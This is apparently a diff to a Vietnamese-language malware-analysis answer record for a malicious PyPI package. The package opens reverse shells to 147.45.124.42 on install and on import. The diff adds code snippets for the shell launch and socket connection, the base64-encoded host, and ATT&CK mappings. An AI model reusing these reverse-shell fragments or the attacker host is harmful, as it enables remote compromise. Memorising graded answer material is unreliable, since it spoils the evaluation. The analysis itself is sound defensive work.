@@ -13,11 +13,12 @@
   },
   "behaviors": [
     {
-      "description": "setup.py ghi đè lệnh install, giải base64 ra host 147.45.124.42, thử kết nối TCP cổng 443/80/8080 rồi chạy /bin/sh -i (reverse shell khi cài gói)",
+      "description": "setup.py giải base64 ra host 147.45.124.42, thử kết nối TCP cổng 443/80/8080 rồi chạy /bin/sh -i khi cài gói",
       "evidence": {
         "tool": "manual",
         "file": "setup.py",
-        "line": 44
+        "line": 44,
+        "snippet": "subprocess.call([\"/bin/sh\", \"-i\"])"
       }
     },
     {
@@ -25,15 +26,17 @@
       "evidence": {
         "tool": "manual",
         "file": "setup.py",
-        "line": 58
+        "line": 58,
+        "snippet": "pid = os.fork()"
       }
     },
     {
-      "description": "__init__.py khi import mở thread nền kết nối TCP tới 147.45.124.42:5555 rồi chạy /bin/bash -i",
+      "description": "Reverse shell: kết nối 147.45.124.42:5555 và gắn /bin/bash -i vào socket",
       "evidence": {
         "tool": "manual",
         "file": "aiogram_sever_patch/__init__.py",
-        "line": 6
+        "line": 6,
+        "snippet": "s.connect((\"147.45.124.42\",5555))"
       }
     }
   ],
@@ -46,52 +49,38 @@
         "file": "aiogram_sever_patch/__init__.py",
         "line": 6
       }
-    },
-    {
-      "type": "path",
-      "value": "/bin/sh -i",
-      "evidence": {
-        "tool": "manual",
-        "file": "setup.py",
-        "line": 44
-      }
-    },
-    {
-      "type": "path",
-      "value": "/bin/bash -i",
-      "evidence": {
-        "tool": "manual",
-        "file": "aiogram_sever_patch/__init__.py",
-        "line": 8
-      }
     }
   ],
   "attack": [
     {
       "id": "T1195.002",
-      "name": "Compromise Software Supply Chain",
-      "evidence": "gói PyPI độc"
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "gói PyPI độc (chuỗi cung ứng)"
     },
     {
       "id": "T1059.006",
-      "name": "Python",
-      "evidence": "mã chạy khi cài (cmdclass install) và khi import"
-    },
-    {
-      "id": "T1059.004",
-      "name": "Unix Shell",
-      "evidence": "setup.py:44 /bin/sh -i; __init__.py:8 /bin/bash -i"
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "setup.py nạp gói khi cài; rule threat-setup-network-in-install"
     },
     {
       "id": "T1095",
       "name": "Non-Application Layer Protocol",
-      "evidence": "socket TCP thô tới 147.45.124.42 (setup.py:29-34, __init__.py:5-6)"
+      "evidence": "socket TCP thô: setup.py:29-34 (cổng 443/80/8080), aiogram_sever_patch/__init__.py:5-6 (cổng 5555)"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "setup.py:44 /bin/sh -i; aiogram_sever_patch/__init__.py:7-8 dup2 rồi /bin/bash -i"
     },
     {
       "id": "T1027",
       "name": "Obfuscated Files or Information",
-      "evidence": "setup.py:10 host giấu bằng base64"
+      "evidence": "setup.py:10 _H = \"MTQ3LjQ1LjEyNC40Mg==\" (base64 của 147.45.124.42)"
     }
   ],
-  "notes": "[MAL-2025-192953] Đã đọc mã trong VM (12/12). IP ghi không kèm cổng vì metrics so IOC khớp chính xác: setup.py dùng cổng 443/80/8080 (host base64 'MTQ3LjQ1LjEyNC40Mg=='), __init__.py dùng 5555. Bỏ T1071.001 vì kết nối là socket TCP thô."
+  "notes": "[MAL-2025-192953] Đã đọc mã trong VM (12/12). IP ghi không kèm cổng vì metrics so IOC khớp chính xác: setup.py dùng cổng 443/80/8080, __init__.py dùng 5555.",
+  "unknowns": [
+    "T1071.001 của đáp án cũ sai (TCP thô, không phải HTTP), đã thay bằng T1095",
+    "/bin/sh -i và /bin/bash -i là lệnh shell, không tính là IOC path"
+  ]
 }
